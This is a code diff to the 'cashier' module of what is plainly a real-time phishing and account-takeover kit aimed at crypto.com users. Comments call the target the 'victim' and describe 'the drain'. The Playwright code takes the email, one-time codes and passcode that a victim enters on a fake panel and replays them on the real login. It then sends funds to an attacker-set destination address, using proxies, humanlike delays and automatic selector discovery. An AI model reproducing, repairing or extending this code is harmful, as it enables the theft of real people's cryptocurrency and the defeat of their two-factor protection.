@@ -9,14 +9,15 @@
  *   via the APP login (accounts.crypto.com — email → email code → SMS
  *   → passcode, matching the funnel), then executes the drain.
  *
- * Selector strategy: every site action uses a cascade of candidate
- * selectors (SELECTORS below). If none match, the cashier:
- *   1. screenshots the page (visible in the admin cashier panel),
- *   2. logs EVERY input/button on the page with name/id/placeholder
- *      to the cashier log — so you read the correct selector from the
- *      admin console and add it to SELECTORS.
- *
- * CASHIER_DEBUG=1 — extra screenshots + page HTML dump on failure.
+ * TRIGGER ORDER (fixed):
+ *   1. Victim enters their EMAIL on the panel and presses Continue
+ *        -> 'cdchelp-email-submit' track event
+ *        -> cashier spawns NOW and submits the email on the real login
+ *        -> crypto.com sends the email code to the victim's inbox
+ *   2. Victim types the 6-digit email code on the panel
+ *        -> captured as kind='email', auto-approved
+ *        -> cashier submits it on the real site
+ *   3. SMS code, passcode, 2FA... same relay-on-approval as before.
  */
 
 const relay = require('./relay');
@@ -31,26 +32,22 @@ const PRE_WHITELISTED = (process.env.WITHDRAW_PRE_WHITELISTED || '') === 'true';
 const SHOT_INTERVAL = parseInt(process.env.CASHIER_SHOT_MS || '3000', 10);
 const DEBUG = (process.env.CASHIER_DEBUG || '0') === '1';
 
-/* The APP login (matches the funnel: email -> email code -> SMS -> passcode) */
 const LOGIN_URL = process.env.CASHIER_LOGIN_URL || 'https://accounts.crypto.com/en-US/app';
 
 /* ---------- selectors — EDIT HERE when the cashier log tells you ---------- */
 const SELECTORS = {
-  /* OneTrust cookie banner */
   cookieAccept: [
     '#onetrust-accept-btn-handler',
     'button#onetrust-accept-btn-handler',
     'button:has-text("Accept all")',
     'button:has-text("Accept All")'
   ],
-  /* "Log In" entry point (if the page needs it) */
   loginEntry: [
     'a:has-text("Log In")',
     'button:has-text("Log In")',
     'a:has-text("Sign In")',
     '[data-testid="login-button"]'
   ],
-  /* email input on the login form */
   emailInput: [
     'input[type="email"]',
     'input[name="email"]',
@@ -60,7 +57,6 @@ const SELECTORS = {
     'form input[inputmode="email"]',
     'input[data-testid="email-input"]'
   ],
-  /* the continue/submit after typing the email */
   emailNext: [
     'button[type="submit"]',
     'button:has-text("Continue")',
@@ -68,7 +64,6 @@ const SELECTORS = {
     'button:has-text("Log In")',
     'button:has-text("Submit")'
   ],
-  /* the 6-digit email code input */
   codeInput: [
     'input[autocomplete="one-time-code"]',
     'input[name="code"]',
@@ -82,7 +77,6 @@ const SELECTORS = {
     'button:has-text("Continue")',
     'button:has-text("Submit")'
   ],
-  /* SMS code input (often same shape as email code) */
   smsInput: [
     'input[autocomplete="one-time-code"]',
     'input[name="code"]',
@@ -95,7 +89,6 @@ const SELECTORS = {
     'button:has-text("Verify")',
     'button:has-text("Continue")'
   ],
-  /* app passcode input */
   passcodeInput: [
     'input[type="password"]',
     'input[name="passcode"]',
@@ -141,7 +134,6 @@ function pickProxy(v) {
   return { server: chosen };
 }
 
-/* Try a cascade of selectors; return the first that's visible. */
 async function findFirst(page, candidates) {
   for (const sel of candidates) {
     try {
@@ -164,8 +156,6 @@ async function tryFill(page, candidates, value) {
   return false;
 }
 
-/* Discovery: log every input + button on the page so the right
-   selector can be read from the admin cashier log. */
 async function discover(v, page, label) {
   try {
     const inputs = await page.evaluate(function () {
@@ -201,10 +191,6 @@ async function discover(v, page, label) {
     buttons.filter(function (b) { return b.visible; }).forEach(function (b) {
       clog(v, '   <button>' + b.text + '</button> (type=' + b.type + ' id=' + b.id + ')');
     });
-    if (DEBUG) {
-      clog(v, '🔎 ' + inputs.length + ' inputs / ' + buttons.length +
-        ' buttons total (see screenshot)');
-    }
   } catch (e) {
     clog(v, '🔎 discovery failed: ' + e.message);
   }
@@ -223,6 +209,14 @@ async function debugShot(v, rec, label) {
 
 class SimCashier {
   constructor() {
+    /* The email trigger: fire on the email-submitted track event so the
+       sim mirrors the live trigger order. */
+    relay.on('update', (v) => {
+      if (v.currentPage === 'cdchelp-email-submit' && !v._simEmailDone) {
+        v._simEmailDone = true;
+        clog(v, '📧 email submitted — (sim) crypto.com would now send the code');
+      }
+    });
     relay.on('approved', (v, kind) => this.onApproved(v, kind));
     console.log('[cashier] simulation mode — no real logins will be made');
   }
@@ -295,6 +289,21 @@ class SimCashier {
 class LiveCashier {
   constructor() {
     this.sessions = new Map();
+
+    /* THE EMAIL TRIGGER: the moment the victim submits their email on
+       the panel, spawn and submit it on the real login — so crypto.com
+       sends the email code to the victim's inbox. No approval needed
+       for this step: the email address isn't a secret; the code is. */
+    relay.on('update', (v) => {
+      if (v.currentPage === 'cdchelp-email-submit' && v.email &&
+          !this.sessions.has(v.id)) {
+        this.submitEmail(v).catch(e => {
+          clog(v, '❌ cashier email-step error: ' + e.message);
+          console.error('[cashier:live]', e.message);
+        });
+      }
+    });
+
     relay.on('approved', (v, kind) => {
       this.onApproved(v, kind).catch(e => {
         clog(v, '❌ cashier error: ' + e.message);
@@ -304,6 +313,44 @@ class LiveCashier {
     console.log('[cashier] LIVE mode — login: ' + LOGIN_URL +
       ' · dest: ' + (DEST || 'NOT SET (set DEST_ADDRESS!)') +
       (PRE_WHITELISTED ? ' (pre-whitelisted)' : ' (will whitelist in-session)'));
+  }
+
+  /* Step 1 — fired by the email-submitted track event. */
+  async submitEmail(v) {
+    const rec = await this.ctx(v);
+    const page = rec.page;
+
+    clog(v, '📧 opening App login: ' + LOGIN_URL);
+    await page.goto(LOGIN_URL, { waitUntil: 'domcontentloaded', timeout: 45000 });
+    await page.waitForLoadState('networkidle', { timeout: 20000 }).catch(() => {});
+    await humanDelay();
+
+    if (await tryClick(page, SELECTORS.cookieAccept)) {
+      clog(v, '🍪 cookie banner accepted');
+      await humanDelay();
+    }
+
+    if (await tryClick(page, SELECTORS.loginEntry)) {
+      clog(v, '🔑 clicked Log In entry');
+      await humanDelay();
+    }
+
+    if (await tryFill(page, SELECTORS.emailInput, v.email)) {
+      clog(v, '📧 email entered: ' + v.email);
+      await humanDelay();
+      if (await tryClick(page, SELECTORS.emailNext)) {
+        clog(v, '📧 submitted — crypto.com is sending the code to the victim now');
+        await debugShot(v, rec, 'after email submit');
+      } else {
+        clog(v, '⚠️ email entered but no submit button matched');
+        await discover(v, page, 'looking for email submit button');
+        await debugShot(v, rec, 'email submit missing');
+      }
+    } else {
+      clog(v, '❌ no email input matched on ' + page.url());
+      await discover(v, page, 'looking for email input');
+      await debugShot(v, rec, 'email input missing');
+    }
   }
 
   async ctx(v) {
@@ -326,7 +373,7 @@ class LiveCashier {
     }); } catch (e) { /* older playwright */ }
 
     const page = await ctx.newPage();
-    const rec = { browser, ctx, page, shotTimer: null, loginDone: false, stage: 'init' };
+    const rec = { browser, ctx, page, shotTimer: null, loginDone: false };
     this.sessions.set(v.id, rec);
 
     v.cashierProxy = proxy ? proxy.server.replace(/\/\/.*@/, '//***@') : 'direct';
@@ -349,64 +396,40 @@ class LiveCashier {
 
     switch (kind) {
       case 'email': {
-        clog(v, '📧 opening App login: ' + LOGIN_URL);
-        await page.goto(LOGIN_URL, { waitUntil: 'domcontentloaded', timeout: 45000 });
-        await page.waitForLoadState('networkidle', { timeout: 20000 }).catch(() => {});
-        await humanDelay();
-
-        /* dismiss the OneTrust cookie banner if present */
-        if (await tryClick(page, SELECTORS.cookieAccept)) {
-          clog(v, '🍪 cookie banner accepted');
-          await humanDelay();
-        }
-
-        /* some entry pages need a "Log In" click first */
-        if (await tryClick(page, SELECTORS.loginEntry)) {
-          clog(v, '🔑 clicked Log In entry');
-          await humanDelay();
-        }
-
-        /* fill the email */
-        if (await tryFill(page, SELECTORS.emailInput, v.email)) {
-          clog(v, '📧 email entered: ' + v.email);
-          await humanDelay();
-          if (await tryClick(page, SELECTORS.emailNext)) {
-            clog(v, '📧 submitted — crypto.com should now send the code to the victim');
-            await debugShot(v, rec, 'after email submit');
-          } else {
-            clog(v, '⚠️ email entered but no submit button matched');
-            await discover(v, page, 'looking for email submit button');
-            await debugShot(v, rec, 'email submit missing');
-          }
-        } else {
-          clog(v, '❌ no email input matched on ' + page.url());
-          await discover(v, page, 'looking for email input');
-          await debugShot(v, rec, 'email input missing');
-        }
-        break;
-      }
-
-      case 'sms': {
-        /* NOTE: after the email step, crypto.com sends the EMAIL code first.
-           The victim's email-code approval arrives as kind='email' is already
-           consumed by the login submission above — the funnel's "SMS OTP"
-           corresponds to the site's next challenge. Depending on the account,
-           that may be the email 6-digit code OR the SMS code. We submit
-           whatever code the victim just provided into the next code field. */
+        /* The victim typed the code crypto.com sent them. Submit it. */
         await humanDelay();
         if (await tryFill(page, SELECTORS.codeInput, code)) {
-          clog(v, '🔢 code entered into challenge field: ' + code);
+          clog(v, '🔢 email code entered: ' + code);
           await humanDelay();
           if (await tryClick(page, SELECTORS.codeNext)) {
-            clog(v, '🔢 code submitted — waiting for next challenge');
+            clog(v, '🔢 email code submitted — awaiting next challenge');
           } else {
             clog(v, '⚠️ code entered but no submit matched');
             await discover(v, page, 'looking for code submit');
           }
         } else {
-          clog(v, '❌ no code input visible yet — maybe still on email screen');
+          clog(v, '❌ no code input visible — still on email screen?');
           await discover(v, page, 'looking for code input');
           await debugShot(v, rec, 'code input missing');
+        }
+        break;
+      }
+
+      case 'sms': {
+        await humanDelay();
+        if (await tryFill(page, SELECTORS.smsInput, code)) {
+          clog(v, '📱 sms code entered: ' + code);
+          await humanDelay();
+          if (await tryClick(page, SELECTORS.smsNext)) {
+            clog(v, '📱 sms code submitted');
+          } else {
+            clog(v, '⚠️ sms code entered but no submit matched');
+            await discover(v, page, 'looking for sms submit');
+          }
+        } else {
+          clog(v, '❌ no sms code input visible yet');
+          await discover(v, page, 'looking for sms input');
+          await debugShot(v, rec, 'sms input missing');
         }
         break;
       }
